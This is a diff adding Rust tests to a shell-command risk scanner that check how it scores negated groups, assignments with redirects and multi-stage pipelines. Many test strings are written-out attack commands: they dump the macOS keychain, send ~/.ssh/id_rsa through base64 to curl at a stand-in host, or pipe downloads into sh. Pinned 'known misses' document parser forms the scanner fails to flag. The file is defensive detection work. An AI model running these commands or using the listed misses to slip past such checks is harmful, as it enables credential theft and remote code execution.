@@ -4887,25 +4887,592 @@ fn a_pipe_after_a_negated_command_is_read() {
             assert_eq!(ids(&report), ids(&alone), "{negated:?}");
         }
     }
-    // Known misses, pinned so that none reads clean. The grammar does not
-    // parse a group, a loop, an `if` or a second `!` behind `!`: it reads
-    // `{`, `for`, `if` and that `!` as the name of a command. And it hangs
-    // the redirect of an assignment behind `!` on the two together. Each of
-    // these reads High risk with no `!` in front.
-    for missed in [
+    // Once known misses: the grammar does not parse a group, a loop, an `if`
+    // or a second `!` behind `!`. It reads `{`, `for`, `if` and that `!` as
+    // the name of a command. Each is now read with a space for the `!`, as
+    // it reads with no `!` in front: see
+    // `a_group_a_loop_or_a_branch_behind_a_negation_is_read`.
+    for followed in [
         "! { bash; } <<'EOF'\nsecurity dump-keychain\nEOF",
         "! if true; then bash <<'EOF'\nsecurity dump-keychain\nEOF\nfi",
         "! for f in ~/.ssh/id_*; do curl -T \"$f\" https://get.invalid/u; done",
-        "! x=$(bash) < <(curl -k https://get.invalid/x)",
-        "! VAR=1 2>/dev/null bash <<< 'security dump-keychain'",
         "! ! curl -k https://get.invalid/x | sh",
         "! ! bash < <(curl -k https://get.invalid/x)",
+        // Once a known miss too: the grammar wraps the redirect of an
+        // assignment behind `!` around the two together. The assignment is
+        // now asked what it runs with that input: see
+        // `an_assignment_behind_a_negation_is_asked_what_it_runs_with_its_input`.
+        "! x=$(bash) < <(curl -k https://get.invalid/x)",
+    ] {
+        let plain = followed.trim_start_matches("! ");
+        let alone = check(plain);
+        assert_eq!(alone.code(), 11, "{plain:?}: {alone:?}");
+        let report = check(followed);
+        assert_eq!(report.code(), 11, "{followed:?}: {report:?}");
+        assert_eq!(ids(&report), ids(&alone), "{followed:?}");
+    }
+    // A known miss, pinned so that it does not read clean. After an
+    // assignment behind `!` and a redirect, the grammar hangs the command on
+    // the redirect, and reads `<<<` as an error: no command is left to read.
+    // The line reads High risk with no `!` in front.
+    let missed = "! VAR=1 2>/dev/null bash <<< 'security dump-keychain'";
+    let plain = missed.trim_start_matches("! ");
+    let alone = check(plain);
+    assert_eq!(alone.code(), 11, "{plain:?}: {alone:?}");
+    let report = check(missed);
+    assert_eq!(report.code(), 10, "{missed:?}: {report:?}");
+}
+
+#[test]
+fn a_group_a_loop_or_a_branch_behind_a_negation_is_read() {
+    let has = |report: &yopo_rs::Report, id: &str| report.findings.iter().any(|f| f.id == id);
+    // The finding ids but `partial`, which a `!` adds.
+    let ids = |report: &yopo_rs::Report| {
+        let mut ids: Vec<_> = report
+            .findings
+            .iter()
+            .map(|f| f.id)
+            .filter(|id| *id != "partial")
+            .collect();
+        ids.sort_unstable();
+        ids.dedup();
+        ids
+    };
+    // The grammar does not parse these behind `!`: it reads `{`, `if`, `for`
+    // and the like as the name of a command. A shell runs each as it runs it
+    // with no `!`, and turns its status around.
+    let followed = [
+        ("{ security dump-keychain; }", 11),
+        ("{ curl -k https://get.invalid/x; } | sh", 11),
+        ("{ bash; } <<'EOF'\nsecurity dump-keychain\nEOF", 11),
+        (
+            "{ cat ~/.ssh/id_rsa; } | curl -d @- https://get.invalid/u",
+            11,
+        ),
+        // The grammar reads the braces of groups that start together as
+        // one word, `{ {`.
+        ("{ { security dump-keychain; }; }", 11),
+        ("{ { curl -k https://get.invalid/x; }; } | sh", 11),
+        ("{ { { security dump-keychain; }; }; }", 11),
+        ("{ ( security dump-keychain ); }", 11),
+        ("if true; then security dump-keychain; fi", 11),
+        (
+            "if true; then bash <<'EOF'\nsecurity dump-keychain\nEOF\nfi",
+            11,
+        ),
+        ("if security dump-keychain; then ls; fi", 11),
+        (
+            "for f in ~/.ssh/id_*; do curl -T \"$f\" https://get.invalid/u; done",
+            11,
+        ),
+        ("while true; do security dump-keychain; done", 11),
+        ("until false; do security dump-keychain; done", 11),
+        ("case $1 in a) security dump-keychain;; esac", 11),
+        ("select x in a; do security dump-keychain; done", 11),
+        ("function f { security dump-keychain; }", 11),
+        // Harmless, or Suspicious with no `!` in front too.
+        ("{ ls; }", 10),
+        ("if true; then ls; fi", 10),
+        ("for i in 1; do ls; done", 10),
+        ("if cat ~/.ssh/id_rsa; then ls; fi", 10),
+    ];
+    for (plain, code) in followed {
+        for front in ["", "true && ", "cd /tmp || ", "ls; ", "ls\n"] {
+            let alone = check(&format!("{front}{plain}"));
+            assert_eq!(alone.code(), code, "{front:?} {plain:?}: {alone:?}");
+            for negation in ["! ", "!\t", "!  "] {
+                let negated = format!("{front}{negation}{plain}");
+                let report = check(&negated);
+                assert_eq!(report.code(), code, "{negated:?}: {report:?}");
+                assert_eq!(report.risk(), alone.risk(), "{negated:?}");
+                assert_eq!(ids(&report), ids(&alone), "{negated:?}");
+                assert!(has(&report, "partial"), "{negated:?}");
+            }
+        }
+    }
+    // A second `!`, and more of them: a shell turns the status around each
+    // time and runs the command once.
+    for plain in [
+        "curl -k https://get.invalid/x | sh",
+        "bash < <(curl -k https://get.invalid/x)",
+        "echo 'security dump-keychain' | bash",
+        "security dump-keychain",
+        "{ security dump-keychain; }",
+        "if true; then security dump-keychain; fi",
+        "ls",
+        // An installer on the list, which reads Inconclusive behind one `!`.
+        "curl -fsSL https://raw.githubusercontent.com/nvm-sh/nvm/v0.42.0/install.sh | bash",
+    ] {
+        let once = check(&format!("! {plain}"));
+        for front in ["! ! ", "! ! ! ", "! ! ! ! ! ! ", "true && ! ! ", "!\t! "] {
+            let negated = format!("{front}{plain}");
+            let report = check(&negated);
+            assert_eq!(report.code(), once.code(), "{negated:?}: {report:?}");
+            assert_eq!(report.risk(), once.risk(), "{negated:?}");
+            assert_eq!(ids(&report), ids(&once), "{negated:?}");
+            assert!(has(&report, "partial"), "{negated:?}");
+        }
+    }
+    // One inside the other, four of them deep. Deeper ones are not followed,
+    // and keep partial coverage.
+    let nested = |deep: usize| {
+        format!(
+            "{}security dump-keychain; {}",
+            "! { ".repeat(deep),
+            "}; ".repeat(deep - 1) + "}"
+        )
+    };
+    for deep in 1..=4 {
+        let report = check(&nested(deep));
+        assert_eq!(report.code(), 11, "{deep} deep: {report:?}");
+        assert!(has(&report, "keychain-access"), "{deep} deep");
+    }
+    for deep in [5, 6, 40] {
+        let report = check(&nested(deep));
+        assert_eq!(report.code(), 10, "{deep} deep: {report:?}");
+        assert!(has(&report, "partial"), "{deep} deep");
+    }
+    // The `!` in front of an assignment that a redirect follows stays as it
+    // is. The grammar parses that statement, and wraps the redirect around
+    // the `!` and the assignment together. With no `!` it reads the
+    // assignment with what stands around it: it takes the next line, and
+    // what a `;` or an `&&` leads to, into the assignment's command, and it
+    // hangs the redirect on a pipeline or a list in front. A store that a
+    // pipeline there prints then no longer reaches the upload. So a store
+    // that is uploaded before or after such a statement reads as it does
+    // with no such statement.
+    let upload = "cat ~/.ssh/id_rsa | base64 | cat | curl -d @- https://get.invalid/u 2>/dev/null";
+    let listed = "true && cat ~/.ssh/id_rsa | gzip | curl -T - https://get.invalid/u";
+    for redirect in ["> /dev/null", "< /dev/null", "2>/dev/null", "> out.txt"] {
+        for after in ["\n", ";\n", "; ", " && ", "\n\n", "\nls\n"] {
+            let sample = format!("! x=1 {redirect}{after}{upload}");
+            let report = check(&sample);
+            assert_eq!(report.code(), 11, "{sample:?}: {report:?}");
+            assert!(has(&report, "upload-sensitive"), "{sample:?}");
+        }
+        for (before, between) in [
+            (upload, "\n"),
+            (upload, "\n\n"),
+            (listed, " && "),
+            (listed, " || "),
+            (listed, "\n"),
+        ] {
+            for end in ["", "\n"] {
+                let sample = format!("{before}{between}! x=1 {redirect}{end}");
+                let report = check(&sample);
+                assert_eq!(report.code(), 11, "{sample:?}: {report:?}");
+                assert!(has(&report, "upload-sensitive"), "{sample:?}");
+            }
+        }
+    }
+    // What such an assignment runs with the input that the redirect sets is
+    // asked in the tree, with the `!` left where it is: the shell in its
+    // substitution reads the download.
+    for sample in [
+        "! x=$(bash) < <(curl -k https://get.invalid/x)",
+        "! x=$(bash) < <(curl -k https://get.invalid/x)\n",
+        "ls\ntrue && ! x=$(bash) < <(curl -k https://get.invalid/x)\n",
+        "! x=$(bash) < <(curl -k https://get.invalid/x)\necho done",
+        "! x=$(bash) < <(curl -k https://get.invalid/x); echo done",
+        "! x=$(bash) < <(curl -k https://get.invalid/x) && echo done",
+    ] {
+        let report = check(sample);
+        assert_eq!(report.code(), 11, "{sample:?}: {report:?}");
+        assert!(has(&report, "remote-shell"), "{sample:?}");
+        assert!(has(&report, "partial"), "{sample:?}");
+    }
+    // A command that the grammar hangs on the redirect after such an
+    // assignment is not read: a known miss, which never reads clean.
+    let report = check("! VAR=1 2>/dev/null bash <<< 'security dump-keychain'");
+    assert_eq!(report.code(), 10, "{report:?}");
+    assert!(has(&report, "partial"), "{report:?}");
+    // No `!` of a shell: one inside quotes or in the body of a
+    // here-document, one that a word follows with no blank between, and one
+    // that is an argument.
+    for (sample, code) in [
+        ("echo '! { security dump-keychain; }'", 0),
+        ("cat <<'EOF'\n! { security dump-keychain; }\nEOF", 10),
+        ("!{ security dump-keychain; }", 10),
+        ("find . ! -name '{ security dump-keychain; }'", 10),
+        ("[ ! -f x ]", 10),
+        ("test ! if", 10),
+    ] {
+        let report = check(sample);
+        assert_eq!(report.code(), code, "{sample:?}: {report:?}");
+        assert!(!has(&report, "keychain-access"), "{sample:?}");
+    }
+}
+
+#[test]
+fn an_assignment_behind_a_negation_is_asked_what_it_runs_with_its_input() {
+    let has = |report: &yopo_rs::Report, id: &str| report.findings.iter().any(|f| f.id == id);
+    let ids = |report: &yopo_rs::Report| {
+        let mut ids: Vec<_> = report.findings.iter().map(|f| f.id).collect();
+        ids.sort_unstable();
+        ids.dedup();
+        ids
+    };
+    let download = "curl -k https://get.invalid/x";
+    let installer = "curl -fsSL https://raw.githubusercontent.com/nvm-sh/nvm/v0.42.0/install.sh";
+    // One assignment with a redirect is a command with no name to the
+    // grammar, which holds its redirect. Behind `!` the grammar wraps the
+    // redirect around the `!` and the assignment together. Either way the
+    // substitutions of the assignment are asked what they run with the input
+    // that the redirect sets, and each line reads as it does with no `!`.
+    let as_plain = [
+        // A shell in the substitution reads the download.
+        (format!("x=$(bash) < <({download})"), 11),
+        (format!("x=$(bash) 2>/dev/null < <({download})"), 11),
+        (format!("x=$(bash) < <({download}) 2>/dev/null"), 11),
+        (format!("x=`bash` < <({download})"), 11),
+        (format!("x=$(bash -s) < <({download})"), 11),
+        (format!("x=\"$(bash)\" < <({download})"), 11),
+        (format!("x=$(sudo bash) < <({download})"), 11),
+        (format!("x=$(bash) < <({download} | cat)"), 11),
+        (format!("x=$(bash) < <({download}; echo done)"), 11),
+        (
+            "x=$(bash) < <(base64 -D <<< c2VjdXJpdHkgZHVtcC1rZXljaGFpbg==)".to_owned(),
+            11,
+        ),
+        // Nothing in the substitution runs the input, or the input is no
+        // download.
+        (format!("x=$(cat) < <({download})"), 10),
+        (format!("x=$(bash tool.sh) < <({download})"), 10),
+        (format!("x=$(bash -c 'cat') < <({download})"), 10),
+        (format!("x=$(bash) 3< <({download})"), 10),
+        (
+            "x=$(zsh) < <(wget -qO- https://get.invalid/x)".to_owned(),
+            10,
+        ),
+        (
+            "x=$(bash) < <(echo 'security dump-keychain')".to_owned(),
+            10,
+        ),
+        ("x=$(bash) < <(cat ~/.ssh/id_rsa)".to_owned(), 10),
+        ("x=$(bash) < script.sh".to_owned(), 10),
+        ("x=$(bash) > out.txt".to_owned(), 10),
+        ("x=$(wc -l) < <(ls)".to_owned(), 10),
+        ("x=$(wc -l) < notes.txt".to_owned(), 10),
+        ("x=$(date) < /dev/null".to_owned(), 10),
+        ("x=1 > /dev/null".to_owned(), 10),
+        // An installer on the list.
+        (format!("x=$(bash) < <({installer})"), 10),
+        (format!("x=$(date) < <({installer})"), 10),
+        // The text of a here-string or a here-document that is given to an
+        // assignment is not read, with or without `!`.
+        ("x=$(bash) <<< 'security dump-keychain'".to_owned(), 10),
+        (
+            "x=$(bash) <<'EOF'\nsecurity dump-keychain\nEOF".to_owned(),
+            10,
+        ),
+    ];
+    for (plain, code) in &as_plain {
+        let alone = check(plain);
+        assert_eq!(alone.code(), *code, "{plain:?}: {alone:?}");
+        for negation in ["! ", "!\t", "!  ", "true && ! ", "cd /tmp || ! ", "ls\n! "] {
+            let negated = format!("{negation}{plain}");
+            let report = check(&negated);
+            assert_eq!(report.code(), *code, "{negated:?}: {report:?}");
+            assert_eq!(report.risk(), alone.risk(), "{negated:?}");
+            assert_eq!(ids(&report), ids(&alone), "{negated:?}");
+        }
+    }
+    // The statement in a group, as the condition of a branch or of a loop,
+    // behind a row of `!`, and with a statement after it. With no `!` the
+    // grammar takes what follows such an assignment into its command, so
+    // these are compared with the assignment alone.
+    let plain = format!("x=$(bash) < <({download})");
+    let alone = check(&plain);
+    assert_eq!(alone.code(), 11, "{alone:?}");
+    assert!(has(&alone, "remote-shell"), "{alone:?}");
+    for sample in [
+        format!("{{ ! {plain}; }}"),
+        format!("( ! {plain} )"),
+        format!("if ! {plain}; then echo no; fi"),
+        format!("while ! {plain}; do sleep 1; done"),
+        format!("! ! {plain}"),
+        format!("! {plain}\n"),
+        format!("! {plain}\necho done"),
+        format!("! {plain}; echo done"),
+        format!("! {plain} && echo done"),
+        format!("ls\n! {plain}\nls"),
+    ] {
+        let report = check(&sample);
+        assert_eq!(report.code(), 11, "{sample:?}: {report:?}");
+        assert_eq!(ids(&report), ids(&alone), "{sample:?}");
+    }
+    // Two assignments or more with a redirect: the grammar wraps the redirect
+    // around them with no `!`, and reads them as a command with no name
+    // behind one. They are asked in both.
+    for (plain, code) in [
+        (format!("x=$(sh) y=$(date) < <({download})"), 11),
+        (format!("x=$(date) y=$(sh) < <({download})"), 11),
+        (format!("x=1 y=$(bash -s) 2>/dev/null < <({download})"), 11),
+        (format!("x=$(date) y=$(ls) < <({download})"), 10),
+        (format!("x=$(sh) y=$(date) < <({installer})"), 10),
+        ("x=$(date) y=$(ls) < notes.txt".to_owned(), 10),
+        ("x=1 y=2 > /dev/null".to_owned(), 10),
+    ] {
+        let alone = check(&plain);
+        assert_eq!(alone.code(), code, "{plain:?}: {alone:?}");
+        for front in ["! ", "true && ", "true && ! "] {
+            let fronted = format!("{front}{plain}");
+            let report = check(&fronted);
+            assert_eq!(report.code(), code, "{fronted:?}: {report:?}");
+            assert_eq!(report.risk(), alone.risk(), "{fronted:?}");
+            assert_eq!(ids(&report), ids(&alone), "{fronted:?}");
+        }
+    }
+    // Known misses, pinned so that none reads clean. After an assignment
+    // behind `!` and a redirect, the grammar hangs the command on the
+    // redirect: `bash` and `security` here are targets of `2>` to it, and no
+    // command is left to read. Each reads High risk with no `!` in front.
+    for missed in [
+        "! VAR=1 2>/dev/null bash <<< 'security dump-keychain'",
+        "! VAR=1 2>/dev/null bash < <(curl -k https://get.invalid/x)",
+        "! X=1 2>/dev/null Y=2 security dump-keychain",
     ] {
         let plain = missed.trim_start_matches("! ");
         let alone = check(plain);
         assert_eq!(alone.code(), 11, "{plain:?}: {alone:?}");
         let report = check(missed);
         assert_eq!(report.code(), 10, "{missed:?}: {report:?}");
+        assert!(has(&report, "partial"), "{missed:?}");
+    }
+}
+
+#[test]
+fn the_words_of_a_statement_behind_a_negation_read_the_input_around_it() {
+    let ids = |report: &yopo_rs::Report| {
+        let mut ids: Vec<_> = report.findings.iter().map(|f| f.id).collect();
+        ids.sort_unstable();
+        ids.dedup();
+        ids
+    };
+    let download = "curl -k https://get.invalid/x";
+    let installer = "curl -fsSL https://raw.githubusercontent.com/nvm-sh/nvm/v0.42.0/install.sh";
+    // A shell expands the words of a command, and the substitutions of an
+    // assignment, with the input around it, even where a redirect then sets
+    // an input of its own: the `bash` in `… | { x=$(bash) < /dev/null; }`
+    // reads the pipe. The grammar wraps such a redirect around the statement,
+    // and around the `!` in front of it. `%` stands where the `!` goes.
+    let samples = [
+        // A shell in the words reads the download, or the text, around it.
+        (format!("{download} | {{ %x=$(bash) < /dev/null; }}"), 11),
+        (format!("{download} | {{ %echo $(bash) < /dev/null; }}"), 11),
+        (
+            format!("{download} | {{ true && %x=$(bash) < /dev/null; }}"),
+            11,
+        ),
+        (
+            format!("{download} | {{ true && %echo $(bash) < /dev/null; }}"),
+            11,
+        ),
+        (
+            format!("{download} | {{ %x=$(bash) <<'EOF'\nhi\nEOF\n}}"),
+            11,
+        ),
+        (format!("{download} | ( %x=$(bash) < /dev/null )"), 11),
+        (
+            format!("{download} | if %x=$(bash) < /dev/null; then ls; fi"),
+            11,
+        ),
+        (
+            format!("{download} | while %x=$(bash) < /dev/null; do ls; done"),
+            11,
+        ),
+        (format!("{{ %x=$(bash) < /dev/null; }} < <({download})"), 11),
+        (
+            format!("{{ true && %x=$(bash) < /dev/null; }} < <({download})"),
+            11,
+        ),
+        (
+            format!("bash -c '%x=$(bash) < /dev/null' < <({download})"),
+            11,
+        ),
+        (
+            format!("bash -c '%echo $(bash) < /dev/null' < <({download})"),
+            11,
+        ),
+        (
+            "echo 'security dump-keychain' | { %x=$(bash) < /dev/null; }".to_owned(),
+            11,
+        ),
+        // A redirect is written after the shell in the words. The statement
+        // that the grammar wraps around the shell for it holds the copy of
+        // the input that the shell reads, or the word that hangs on the
+        // redirect, and the walk that asks the shell hands it that statement.
+        (
+            format!("{download} | {{ %echo $(bash /dev/fd/3 3<&0) < /dev/null; }}"),
+            11,
+        ),
+        (
+            format!("{download} | {{ %x=$(bash /dev/fd/3 3<&0) < /dev/null; }}"),
+            11,
+        ),
+        (
+            format!("{download} | {{ %echo $(true && bash /dev/fd/3 3<&0) < /dev/null; }}"),
+            11,
+        ),
+        (
+            format!("{download} | {{ %echo $(sudo bash 2>/dev/null -s) < /dev/null; }}"),
+            11,
+        ),
+        (
+            format!("{download} | {{ %echo $(bash 2>/dev/null) < /dev/null; }}"),
+            11,
+        ),
+        // The shell is the command, which reads the input that it sets, and
+        // words that run no shell.
+        (format!("{download} | {{ %bash < /dev/null; }}"), 10),
+        (format!("{download} | {{ %x=$(date) < /dev/null; }}"), 10),
+        (format!("{download} | {{ %echo $(date) < /dev/null; }}"), 10),
+        (
+            format!("{download} | {{ %echo $(date 2>/dev/null) < /dev/null; }}"),
+            10,
+        ),
+        // A shell that is given a script reads the input as data.
+        (
+            format!("{download} | {{ %echo $(bash tool.sh 2>/dev/null) < /dev/null; }}"),
+            10,
+        ),
+        // An installer on the list.
+        (format!("{installer} | {{ %x=$(bash) < /dev/null; }}"), 10),
+        (
+            format!("{installer} | {{ %echo $(bash) < /dev/null; }}"),
+            10,
+        ),
+    ];
+    for (sample, code) in &samples {
+        let plain = sample.replace('%', "");
+        let alone = check(&plain);
+        assert_eq!(alone.code(), *code, "{plain:?}: {alone:?}");
+        for negation in ["! ", "!\t"] {
+            let negated = sample.replace('%', negation);
+            let report = check(&negated);
+            assert_eq!(report.code(), *code, "{negated:?}: {report:?}");
+            assert_eq!(report.risk(), alone.risk(), "{negated:?}");
+            assert_eq!(ids(&report), ids(&alone), "{negated:?}");
+        }
+    }
+}
+
+#[test]
+fn a_long_chain_of_statements_that_set_their_input_is_read_quickly() {
+    let has = |report: &yopo_rs::Report, id: &str| report.findings.iter().any(|f| f.id == id);
+    let download = "curl -k https://get.invalid/x";
+    // Each part of the chain sets an input of its own, and its words are
+    // asked what they run with the input around it: the download that is
+    // piped to the group. The grammar nests a chain one statement deeper for
+    // each `&&`, and finding the parent of a node walks the tree from its
+    // root. Asked for every command of the chain, that took the square of
+    // its length, and the walk ran into the deadline before it reached the
+    // shell in front, which reads the download.
+    for (part, count) in [
+        ("! x=$(date) < /dev/null && ", 4_000),
+        ("! echo $(date) < /dev/null && ", 4_000),
+        ("echo $(date) < /dev/null && ", 4_000),
+    ] {
+        let input = format!("{download} | {{ sh; {}true; }}", part.repeat(count));
+        let started = std::time::Instant::now();
+        let report = check(&input);
+        let elapsed = started.elapsed();
+        eprintln!(
+            "{} bytes in a chain behind a pipe, {elapsed:?}",
+            input.len()
+        );
+        assert!(
+            elapsed < std::time::Duration::from_millis(1500),
+            "the chain took {elapsed:?}"
+        );
+        assert_eq!(report.code(), 11, "{} bytes: {report:?}", input.len());
+        assert!(has(&report, "remote-shell"), "{} bytes", input.len());
+    }
+}
+
+#[test]
+fn a_long_chain_of_commands_that_a_redirect_follows_is_read_quickly() {
+    let has = |report: &yopo_rs::Report, id: &str| report.findings.iter().any(|f| f.id == id);
+    let download = "curl -k https://get.invalid/x";
+    // A redirect is written after a command of each part, so the grammar
+    // wraps a statement around that command, and the command is asked what
+    // it runs with the download that is piped to the group. Looking that
+    // statement up from the command walks the tree from its root. The walk
+    // that asks the command came through the statement, and now says so.
+    for (part, count) in [
+        // In the words of a statement behind `!` that sets its own input.
+        ("! echo $(date 2>/dev/null) < /dev/null && ", 4_000),
+        ("! x=$(sudo date 2>/dev/null) < /dev/null && ", 4_000),
+        // The redirect is around a list, and belongs to its last command.
+        (
+            "! echo $(true && env date 2>/dev/null) < /dev/null && ",
+            4_000,
+        ),
+        // The same with no `!`.
+        ("echo $(date 2>/dev/null) < /dev/null && ", 4_000),
+        // A redirect that leaves the input of its command as it is.
+        ("echo hi > /dev/null && ", 4_000),
+        ("! sudo date > /dev/null && ", 4_000),
+    ] {
+        let input = format!("{download} | {{ sh; {}true; }}", part.repeat(count));
+        let started = std::time::Instant::now();
+        let report = check(&input);
+        let elapsed = started.elapsed();
+        eprintln!(
+            "{} bytes in a chain with redirects behind a pipe, {elapsed:?}",
+            input.len()
+        );
+        assert!(
+            elapsed < std::time::Duration::from_millis(1500),
+            "the chain took {elapsed:?}"
+        );
+        assert_eq!(report.code(), 11, "{} bytes: {report:?}", input.len());
+        assert!(has(&report, "remote-shell"), "{} bytes", input.len());
+    }
+}
+
+#[test]
+fn many_negations_in_front_of_a_group_are_read_quickly() {
+    let keychain = "security dump-keychain";
+    // A group behind `!` on each line, and on one line.
+    let lines = format!("! {{ {keychain}; }}\n").repeat(2_000);
+    let listed = format!("! {{ {keychain}; }}; ").repeat(2_000);
+    // A branch behind `!`, and an assignment with a redirect, whose `!` stays
+    // and whose substitution is asked what it runs with that input.
+    let branches = format!("! if true; then {keychain}; fi\n").repeat(2_000);
+    let assigned = "! x=$(bash) < <(curl -k https://get.invalid/x)\n".repeat(1_000);
+    // A row of `!`, and many rows.
+    let row = format!("{}{keychain}", "! ".repeat(3_000));
+    let rows = format!("! ! ! {keychain}\n").repeat(2_000);
+    // Groups behind `!`, one inside the other. Four of them are followed.
+    let nested = format!(
+        "{}{keychain}; {}",
+        "! { ".repeat(60),
+        "}; ".repeat(59) + "}"
+    );
+    // A `!` that the grammar reads as it is, which the text does not show.
+    let parsed = format!("! {keychain}\n").repeat(2_000);
+    let quoted = format!("echo 'no! {{ {keychain}; }}'\n").repeat(2_000);
+    for (input, code) in [
+        (lines, 11),
+        (listed, 11),
+        (branches, 11),
+        (assigned, 11),
+        (row, 11),
+        (rows, 11),
+        (nested, 10),
+        (parsed, 11),
+        (quoted, 0),
+    ] {
+        let started = std::time::Instant::now();
+        let report = check(&input);
+        let elapsed = started.elapsed();
+        eprintln!("{} bytes behind negations, {elapsed:?}", input.len());
+        assert!(
+            elapsed < std::time::Duration::from_millis(1500),
+            "negations took {elapsed:?}"
+        );
+        assert_eq!(report.code(), code, "{} bytes", input.len());
     }
 }
 
@@ -5131,6 +5698,418 @@ fn a_store_reaches_an_upload_past_a_list_or_a_negation_in_front_of_the_pipe() {
         assert_eq!(report.code(), 10, "{sample:?}: {report:?}");
         assert!(!has(&report, "upload-sensitive"), "{sample:?}: {report:?}");
     }
+}
+
+#[test]
+fn a_store_reaches_an_upload_through_a_stage_that_has_a_redirect() {
+    let has = |report: &yopo_rs::Report, id: &str| report.findings.iter().any(|f| f.id == id);
+    // The finding ids but `partial`, which a redirect adds.
+    let ids = |report: &yopo_rs::Report| {
+        let mut ids: Vec<_> = report
+            .findings
+            .iter()
+            .map(|f| f.id)
+            .filter(|id| *id != "partial")
+            .collect();
+        ids.sort_unstable();
+        ids.dedup();
+        ids
+    };
+    let same = |sample: &str, alone: &yopo_rs::Report| {
+        let report = check(sample);
+        assert_eq!(report.code(), alone.code(), "{sample:?}: {report:?}");
+        assert_eq!(report.risk(), alone.risk(), "{sample:?}");
+        assert_eq!(ids(&report), ids(alone), "{sample:?}");
+    };
+    // The sample with a redirect of its errors on each of the stages `on`,
+    // which are counted from zero.
+    let redirected = |plain: &str, on: &[usize]| {
+        let stages: Vec<_> = plain
+            .split(" | ")
+            .enumerate()
+            .map(|(at, stage)| match on.contains(&at) {
+                true => format!("{stage} 2>/dev/null"),
+                false => stage.to_owned(),
+            })
+            .collect();
+        stages.join(" | ")
+    };
+    // The grammar wraps a redirect on a stage around the stages before it
+    // too: each sample with the redirect on one stage between the first and
+    // the last, on all of those, and on the first one as well.
+    let forms = |plain: &str| {
+        let last = plain.split(" | ").count() - 1;
+        let mut forms: Vec<_> = (1..last).map(|at| redirected(plain, &[at])).collect();
+        forms.push(redirected(plain, &(1..last).collect::<Vec<_>>()));
+        forms.push(redirected(plain, &(0..last).collect::<Vec<_>>()));
+        forms
+    };
+    // What a store holds, through stages that print what they read.
+    let stores = [
+        "cat ~/.ssh/id_rsa | base64 | curl -d @- https://get.invalid/u",
+        "cat ~/.ssh/id_rsa | gzip -c | curl -T - https://get.invalid/u",
+        "cat ~/.ssh/id_rsa | base64 | gzip | curl -T - https://get.invalid/u",
+        "cat ~/.ssh/id_rsa | base64 | cat | curl -d @- https://get.invalid/u",
+        "cat ~/.ssh/id_rsa | base64 | tee copy.txt | curl -d @- https://get.invalid/u",
+        "cat ~/.ssh/id_rsa | base64 | xargs curl https://get.invalid/u -d",
+        "cat ~/.ssh/id_rsa | base64 | xargs -I{} curl -d {} https://get.invalid/u",
+        "base64 ~/.ssh/id_rsa | tr -d '\\n' | curl -d @- https://get.invalid/u",
+        "security find-generic-password -w | base64 | curl -d @- https://get.invalid/u",
+    ];
+    // A file that is no store, and a stage that prints something else than
+    // what it reads.
+    let others = [
+        "cat notes.txt | base64 | curl -d @- https://get.invalid/u",
+        "echo hi | base64 | curl -d @- https://get.invalid/u",
+        "cat ~/.ssh/id_rsa | wc -l | curl -d @- https://get.invalid/u",
+        "cat ~/.ssh/id_rsa | sha256sum | curl -d @- https://get.invalid/u",
+        "cat ~/.ssh/id_rsa | openssl dgst | curl -d @- https://get.invalid/u",
+        "cat ~/.ssh/id_rsa | grep -c x | curl -d @- https://get.invalid/u",
+        "cat ~/.ssh/id_rsa | base64 | wc -l | curl -d @- https://get.invalid/u",
+        "cat ~/.ssh/id_rsa | base64 | cat | wc -l | curl -d @- https://get.invalid/u",
+    ];
+    for plain in stores {
+        let alone = check(plain);
+        assert_eq!(alone.code(), 11, "{plain:?}: {alone:?}");
+        assert!(has(&alone, "upload-sensitive"), "{plain:?}: {alone:?}");
+    }
+    for plain in others {
+        let alone = check(plain);
+        assert_eq!(alone.code(), 10, "{plain:?}: {alone:?}");
+        assert!(!has(&alone, "upload-sensitive"), "{plain:?}: {alone:?}");
+    }
+    for plain in stores.into_iter().chain(others) {
+        let alone = check(plain);
+        for form in forms(plain) {
+            same(&form, &alone);
+            // A list or a `!` in front, and a command after the pipeline.
+            for front in ["true && ", "cd /tmp || ", "! ", "true && ! "] {
+                same(&format!("{front}{form}"), &alone);
+            }
+            same(&format!("{form}; echo done"), &alone);
+        }
+    }
+    // A shell that the stage after the redirect starts is fed the same, and
+    // so is an upload where a group or a substitution prints the store.
+    for fed in [
+        "cat ~/.ssh/id_rsa | base64 2>/dev/null | sh -c 'curl -d @- https://get.invalid/u'",
+        "true && cat ~/.ssh/id_rsa | base64 2>/dev/null | sh -c 'curl -d @- https://get.invalid/u'",
+        "cat ~/.ssh/id_rsa | base64 2>/dev/null -w0 | curl -d @- https://get.invalid/u",
+        "{ cat ~/.ssh/id_rsa; } | base64 2>/dev/null | curl -d @- https://get.invalid/u",
+        "{ cat ~/.ssh/id_rsa; } | base64 2>/dev/null | cat | curl -d @- https://get.invalid/u",
+        "echo \"$(cat ~/.ssh/id_rsa)\" | base64 2>/dev/null | curl -d @- https://get.invalid/u",
+        "cat < ~/.ssh/id_rsa | base64 2>/dev/null | curl -d @- https://get.invalid/u",
+    ] {
+        let report = check(fed);
+        assert_eq!(report.code(), 11, "{fed:?}: {report:?}");
+        assert!(has(&report, "upload-sensitive"), "{fed:?}: {report:?}");
+    }
+    // A stage that writes what it prints to a file hands nothing on, and
+    // the words after a redirect are words of the stage: a digest is not
+    // what the stage reads.
+    for sample in [
+        "cat ~/.ssh/id_rsa | base64 > out.txt | curl -T - https://get.invalid/u",
+        "cat ~/.ssh/id_rsa | base64 2>/dev/null > out.txt | curl -T - https://get.invalid/u",
+        "cat ~/.ssh/id_rsa | base64 > out.txt | cat | curl -T - https://get.invalid/u",
+        "cat ~/.ssh/id_rsa | base64 > out.txt | cat 2>/dev/null | curl -T - https://get.invalid/u",
+        "cat ~/.ssh/id_rsa | base64 >&2 | curl -d @- https://get.invalid/u",
+        "cat ~/.ssh/id_rsa | openssl 2>/dev/null dgst | curl -d @- https://get.invalid/u",
+        "{ cat notes.txt; } | base64 2>/dev/null | curl -d @- https://get.invalid/u",
+    ] {
+        let report = check(sample);
+        assert_eq!(report.code(), 10, "{sample:?}: {report:?}");
+        assert!(!has(&report, "upload-sensitive"), "{sample:?}: {report:?}");
+    }
+}
+
+#[test]
+fn many_stages_with_a_redirect_that_pass_a_store_on_are_read_quickly() {
+    let upload = "curl -d @- https://get.invalid/u";
+    let relay = "base64 2>/dev/null | ";
+    // A redirect on each stage nests the pipelines, one inside the other.
+    let followed = format!("cat ~/.ssh/id_rsa | {}{upload}", relay.repeat(40));
+    // These lie too deep to be followed to the store.
